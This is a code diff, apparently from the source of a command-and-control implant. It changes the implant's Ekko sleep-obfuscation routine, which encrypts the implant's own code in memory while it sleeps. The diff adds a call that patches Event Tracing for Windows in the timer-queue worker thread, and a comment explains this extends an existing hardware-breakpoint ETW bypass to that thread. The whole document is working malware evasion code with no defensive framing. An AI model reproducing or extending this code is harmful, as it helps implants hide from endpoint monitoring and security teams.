@@ -3,6 +3,7 @@
 #include "api_resolver/resolver.h"
 #include "Utils/obfuscate.h"
 #include "evasion/sleeping/ekko.h"
+#include "evasion/patching/etw_patching.h"
  
 typedef struct _EKKO_USTRING {
     ULONG Length;
@@ -35,6 +36,7 @@ typedef struct _EKKO_CTX {
     pEkkoSystemFunction032    sf;
     pEkkoWaitForSingleObject  wfs;
     pEkkoSetEvent             se;
+    bool (*etwPatch)(void);
 } EKKO_CTX;
 
  
@@ -44,6 +46,10 @@ typedef struct _EKKO_CTX {
 __attribute__((section(".ekko")))
 #endif
 static void EkkoWorker(EKKO_CTX* c) {
+    /* The timer-queue worker is a separate thread created by Windows, so it
+     * does not inherit the beacon thread's hardware breakpoint. Patch it too
+     * (no-op if ETW patching was not enabled). */
+    if (c && c->etwPatch) c->etwPatch();
     c->vp(c->imageBase, c->imageSize, PAGE_READWRITE, c->oldProtect);
     c->sf(&c->img, &c->key);                       // encrypt .text
     c->wfs(c->hSleepEvent, c->jitter);             // sleep (image encrypted)
@@ -184,6 +190,7 @@ void EkkoSleep(DWORD sleepMs) {
     ctx.sf        = g_ekkoSystemFunction032;
     ctx.wfs       = g_ekkoWaitForSingleObject;
     ctx.se        = g_ekkoSetEvent;
+    ctx.etwPatch  = &EtwPatchCurrentThread;
 
     BYTE keyBuf[16] = { 0 };
     for (int i = 0; i < 16; i++) keyBuf[i] = (BYTE)(GetTickCount64() + i) & 0xFF;
